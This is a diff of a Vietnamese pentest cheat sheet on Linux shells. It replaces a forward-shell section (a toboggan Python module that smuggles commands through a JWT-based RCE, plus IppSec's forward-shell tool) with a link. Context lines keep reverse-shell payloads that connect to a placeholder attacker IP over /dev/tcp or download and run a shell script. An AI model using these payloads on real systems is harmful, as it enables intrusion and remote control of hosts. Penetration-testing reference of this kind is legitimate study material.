@@ -55,55 +55,7 @@ echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## <span class="translation-source-anchor" id="forward-shell"></span>Shell chuyển tiếp
-
-Khi có thể khai thác RCE nhưng reverse shell bị chặn bởi tường lửa, NAT hoặc bộ lọc lưu lượng đi ra, forward shell thông qua kênh RCE có thể cung cấp một phiên tương tác bán phần.<sup>[[12]](#references)</sup>
-
-Công cụ được đề xuất cho mục đích này là [toboggan](https://github.com/n3rada/toboggan.git), công cụ này đóng gói một cơ chế thực thi lệnh trong một phiên tương tác.<sup>[[12]](#references)</sup>
-
-Để sử dụng toboggan, hãy tạo một mô-đun Python phù hợp với ngữ cảnh RCE của hệ thống mục tiêu; giao diện mô-đun yêu cầu một hàm `execute(command, timeout)` trả về đầu ra của lệnh.<sup>[[12]](#references)</sup> Ví dụ, mô-đun có tên `nix.py` có thể được cấu trúc như sau:
-
-```python3
-import jwt
-import httpx
-
-def execute(command: str, timeout: float = None) -> str:
-    # Generate JWT Token embedding the command, using space-to-${IFS} substitution for command execution
-    token = jwt.encode(
-        {"cmd": command.replace(" ", "${IFS}")}, "!rLsQaHs#*&L7%F24zEUnWZ8AeMu7^", algorithm="HS256"
-    )
-
-    response = httpx.get(
-        url="https://vulnerable.io:3200",
-        headers={"Authorization": f"Bearer {token}"},
-        timeout=timeout,
-        # ||BURP||
-        verify=False,
-    )
-
-    # Check if the request was successful
-    response.raise_for_status()
-
-    return response.text
-```
-
-Chạy mô-đun bằng cú pháp dòng lệnh hiện tại của toboggan:<sup>[[12]](#references)</sup>
-
-```shell
-toboggan nix.py
-```
-
-Thao tác này khởi chạy phiên tương tác. Với backend Burp Suite tích hợp sẵn, hãy dùng `toboggan --request burp_request.xml`; với backend dạng trình bao lệnh, hãy dùng `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup>
-
-Một lựa chọn khác là phần triển khai forward shell của `IppSec` [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
-
-Bạn cần chỉnh sửa các phần sau:<sup>[[13]](#references)</sup>
-
-- URL của máy chủ dễ bị tấn công
-- Tiền tố và hậu tố của payload (nếu có)
-- Cách gửi payload (tiêu đề? dữ liệu? thông tin bổ sung?)
-
-Sau đó, bạn có thể **gửi lệnh** hoặc dùng **lệnh `upgrade`** để có được một PTY đầy đủ; phần triển khai thăm dò đầu ra theo khoảng thời gian xấp xỉ 1,3 giây.<sup>[[13]](#references)</sup>
+Khi một kênh RCE hiện có hoạt động nhưng shell kết nối ngược bị tường lửa, NAT hoặc bộ lọc lưu lượng ra ngoài chặn, hãy dùng [shell chuyển tiếp qua kênh RCE](../forward-shells-over-rce.md) thay thế.
 
 ## Netcat
 
@@ -495,8 +447,6 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 - [9] [explainshell.com](https://explainshell.com/)
 - [10] [Sổ tay tham khảo Bash: Chuyển hướng](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
 - [11] [Sổ tay tham khảo Bash: Gọi Bash](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
-- [12] [toboggan](https://github.com/n3rada/toboggan)
-- [13] [forward-shell](https://github.com/IppSec/forward-shell)
 - [14] [Hướng dẫn triển khai Global Socket](https://www.gsocket.io/deploy/)
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
